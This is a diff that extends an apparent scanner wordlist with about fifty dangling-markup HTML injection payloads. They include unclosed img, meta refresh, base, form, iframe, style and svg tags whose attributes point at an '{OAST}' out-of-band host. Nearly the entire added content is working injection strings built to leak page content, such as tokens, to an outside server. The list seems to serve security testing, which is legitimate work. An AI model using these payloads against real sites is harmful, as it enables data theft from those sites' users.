@@ -153,4 +153,61 @@
 <video/> TAG INJECTED BEFORE<br>
 <video2/> TAG INJECTED BEFORE<br>
 <wbr/> TAG INJECTED BEFORE<br>
-<xmp/> TAG INJECTED BEFORE<br>
+<xmp/> TAG INJECTED BEFORE<br><img src='//{OAST}/?
+<img src="//{OAST}/?
+<img src=//{OAST}/?
+"><img src='//{OAST}/?
+'><img src="//{OAST}/?
+<image src='//{OAST}/?
+<img/src='//{OAST}/?
+<img src='https://{OAST}/?
+<img src=`//{OAST}/?
+<input type=image src='//{OAST}/?
+<video poster='//{OAST}/?
+<audio src='//{OAST}/?
+<source srcset='//{OAST}/?
+<img srcset='//{OAST}/?
+<link rel=stylesheet href='//{OAST}/?
+<link rel=prefetch href='//{OAST}/?
+<link rel=preload as=image href='//{OAST}/?
+<meta http-equiv="refresh" content='0;URL=https://{OAST}/?
+<meta http-equiv="refresh" content="0;URL=https://{OAST}/?
+"><meta http-equiv="refresh" content='4; URL=//{OAST}/?
+<meta name=referrer content=unsafe-url><img src='//{OAST}/?
+<base href='//{OAST}/
+<base target='
+<base href='//{OAST}/'><a href=x>
+<a href='//{OAST}/?
+<a href="//{OAST}/?
+<form action='//{OAST}/'><textarea name=x>
+<form action='//{OAST}/'><select name=x><option>
+<button form=x formaction='//{OAST}/'>
+<button name=x type=submit formaction='//{OAST}/'><textarea name=y>
+<form action='//{OAST}/' method=post><input type=submit value=Continue><textarea name=x>
+<form><button formaction=//{OAST}/>X</button>
+<textarea>
+<textarea name=x form=f>
+<plaintext>
+<xmp>
+<noscript><p title="
+<noembed><p title="
+<iframe src='//{OAST}/?
+<iframe name='
+<object data='//{OAST}/?
+<embed src='//{OAST}/?
+<table background='//{OAST}/?
+<body background='//{OAST}/?
+<div style="background:url('//{OAST}/?
+<style>@import '//{OAST}/?
+<style>@import url('//{OAST}/?
+<style>body{background:url('//{OAST}/?
+<svg><image href='//{OAST}/?
+<math><a xlink:href='//{OAST}/?
+<portal src='//{OAST}/?
+'"><!--
+--><!--
+<!--
+<![CDATA[
+<option>
+<select><option>
+"><select><option>
